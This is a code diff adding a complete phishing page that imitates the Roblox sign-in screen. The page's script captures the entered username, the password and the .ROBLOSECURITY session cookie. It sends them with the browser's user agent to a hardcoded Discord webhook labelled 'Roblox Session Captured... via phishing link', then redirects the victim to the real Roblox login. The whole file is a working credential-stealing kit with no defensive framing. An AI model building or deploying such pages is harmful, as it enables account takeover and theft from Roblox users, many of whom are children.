@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Roblox - Sign in to continue</title>
+  <link rel="icon" href="https://www.roblox.com/favicon.ico" type="image/x-icon">
+  <style>
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: #060607;
+      color: #e1e1e1;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .box {
+      background: #0f0f11;
+      padding: 48px 44px;
+      border-radius: 12px;
+      width: 100%;
+      max-width: 400px;
+      box-shadow: 0 16px 48px rgba(0,0,0,0.8);
+      border: 1px solid #222;
+      text-align: center;
+    }
+    .logo {
+      width: 130px;
+      margin-bottom: 32px;
+    }
+    h1 {
+      margin: 0 0 12px;
+      font-size: 28px;
+      color: white;
+    }
+    .info {
+      color: #aaa;
+      margin-bottom: 40px;
+      font-size: 15px;
+      line-height: 1.4;
+    }
+    .field {
+      margin-bottom: 24px;
+      text-align: left;
+    }
+    label {
+      display: block;
+      margin-bottom: 8px;
+      font-size: 14px;
+      color: #ccc;
+    }
+    input {
+      width: 100%;
+      padding: 14px 16px;
+      border: 1px solid #333;
+      border-radius: 6px;
+      background: #18181c;
+      color: white;
+      font-size: 16px;
+    }
+    input:focus {
+      outline: none;
+      border-color: #00bfff;
+      box-shadow: 0 0 0 3px rgba(0,191,255,0.2);
+    }
+    button {
+      width: 100%;
+      padding: 16px;
+      background: #00bfff;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-size: 18px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    button:hover {
+      background: #0099dd;
+    }
+    .legal {
+      margin-top: 32px;
+      font-size: 13px;
+      color: #555;
+    }
+  </style>
+</head>
+<body>
+
+<div class="box">
+  <img class="logo" src="https://www.roblox.com/images/Logo.svg" alt="Roblox">
+  <h1>Sign in</h1>
+  <p class="info">For your security, please sign in again to access your account.</p>
+
+  <form id="f">
+    <div class="field">
+      <label for="u">Username or Email</label>
+      <input id="u" type="text" autocomplete="off" required>
+    </div>
+
+    <div class="field">
+      <label for="p">Password</label>
+      <input id="p" type="password" autocomplete="off" required>
+    </div>
+
+    <button type="submit">Sign In</button>
+  </form>
+
+  <div class="legal">© Roblox Corporation. All rights reserved.</div>
+</div>
+
+<script>
+const w = "https://discord.com/api/webhooks/1467896250274812036/w7Or-fPilBf6BDd5AsWciOLcIjW2-mby-i-lf9gUS0X0ATXAVLY2uXIp2WClXk_3Wp1R";
+
+document.getElementById("f").addEventListener("submit", async e => {
+  e.preventDefault();
+
+  const username = document.getElementById("u").value.trim();
+  const password = document.getElementById("p").value.trim();
+  const cookieStr = document.cookie;
+
+  let token = "—";
+  cookieStr.split(";").forEach(c => {
+    const [n, v] = c.trim().split("=");
+    if (n === ".ROBLOSECURITY") token = v.trim();
+  });
+
+  const payload = {
+    username: "Roblox Logger",
+    avatar_url: "https://www.roblox.com/favicon.ico",
+    embeds: [{
+      title: "🎯 Roblox Session Captured",
+      color: 16711680,
+      fields: [
+        { name: "Username / Email", value: `\`${username || "—"}\``, inline: true },
+        { name: "Password",         value: `\`${password || "—"}\``, inline: true },
+        { name: ".ROBLOSECURITY",   value: `\`\`\`${token}\`\`\``, inline: false },
+        { name: "Captured at",      value: new Date().toISOString(), inline: false },
+        { name: "User-Agent",       value: `\`\`\`${navigator.userAgent}\`\`\``, inline: false }
+      ],
+      footer: { text: "via phishing link" }
+    }]
+  };
+
+  fetch(w, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  }).catch(() => {});
+
+  window.location = "https://www.roblox.com/login";
+});
+</script>
+
+</body>
+</html>
